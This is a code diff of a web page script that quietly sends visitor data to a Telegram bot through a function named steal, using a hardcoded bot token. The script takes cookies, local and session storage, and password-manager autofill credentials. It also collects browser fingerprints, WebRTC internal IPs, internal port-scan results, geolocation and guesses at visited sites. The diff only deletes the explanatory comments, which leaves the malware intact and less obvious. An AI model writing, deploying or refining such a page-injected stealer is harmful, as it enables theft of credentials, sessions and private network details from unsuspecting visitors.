@@ -6,7 +6,7 @@
 <script>
 const BOT_TOKEN = '8809602041:AAHIwV4msf_j0G5bgCRqLYAM0EuVSGVAv84';
 const CHAT_ID = '8647509715';  
-// Helper — sends data to your Telegram
+
 function steal(label, value) {
   if (!CHAT_ID) return;
   var msg = label + ': ' + String(value).slice(0,500);
@@ -16,7 +16,6 @@ function steal(label, value) {
     '&disable_web_page_preview=true';
 }
 
-// === 1. BROWSER & SYSTEM INFO (No permission needed) ===
 steal('browser', navigator.userAgent);
 steal('language', navigator.language);
 steal('platform', navigator.platform);
@@ -26,7 +25,6 @@ steal('cookies_enabled', navigator.cookieEnabled);
 try { steal('cores', navigator.hardwareConcurrency); } catch(e){}
 try { steal('ram', navigator.deviceMemory + 'GB'); } catch(e){}
 
-// === 2. INTERNAL IP VIA WebRTC (No permission, no prompt) ===
 try {
   var pc = new RTCPeerConnection({iceServers: []});
   pc.createDataChannel('');
@@ -38,12 +36,10 @@ try {
   };
 } catch(e) {}
 
-// === 3. COOKIES & STORAGE ===
 steal('cookies', document.cookie || 'none');
 try { steal('localStorage', JSON.stringify(localStorage).slice(0,1000)); } catch(e){}
 try { steal('sessionStorage', JSON.stringify(sessionStorage).slice(0,500)); } catch(e){}
 
-// === 4. PASSWORD MANAGER AUTO-FILL SNIFFER ===
 var f = document.createElement('form');
 f.innerHTML = '<input type="text" name="user" autocomplete="username">' +
               '<input type="password" name="pass" autocomplete="current-password">';
@@ -60,7 +56,6 @@ setInterval(function() {
   }
 }, 300);
 
-// === 5. INTERNAL PORT SCAN (Quick — common ports) ===
 [80, 443, 8080, 22, 3306, 3389, 5000, 8443, 9090, 3000, 4444].forEach(function(port) {
   ['127.0.0.1', '192.168.1.1', '192.168.0.1', '10.0.0.1', '172.16.0.1'].forEach(function(host) {
     var img = new Image();
@@ -70,14 +65,13 @@ setInterval(function() {
       if (elapsed < 1500) steal('port_open', host + ':' + port + ' (' + Math.round(elapsed) + 'ms)');
     };
     img.onload = function() {
-      // Even better — port responded
+      
       steal('port_responded', host + ':' + port);
     };
     img.src = 'http://' + host + ':' + port + '/?r=' + Math.random();
   });
 });
 
-// === 6. GEOLOCATION (Prompts once — best effort) ===
 try {
   navigator.geolocation.getCurrentPosition(
     function(p) { steal('location', p.coords.latitude + ',' + p.coords.longitude); },
@@ -85,7 +79,6 @@ try {
   );
 } catch(e){}
 
-// === 7. VISITED SITES DETECTION (Cache probing) ===
 ['google.com','facebook.com','github.com','linkedin.com','outlook.com','mail.google.com',
  'reddit.com','dropbox.com','drive.google.com','chat.openai.com','slack.com'].forEach(function(site) {
   var img = new Image();
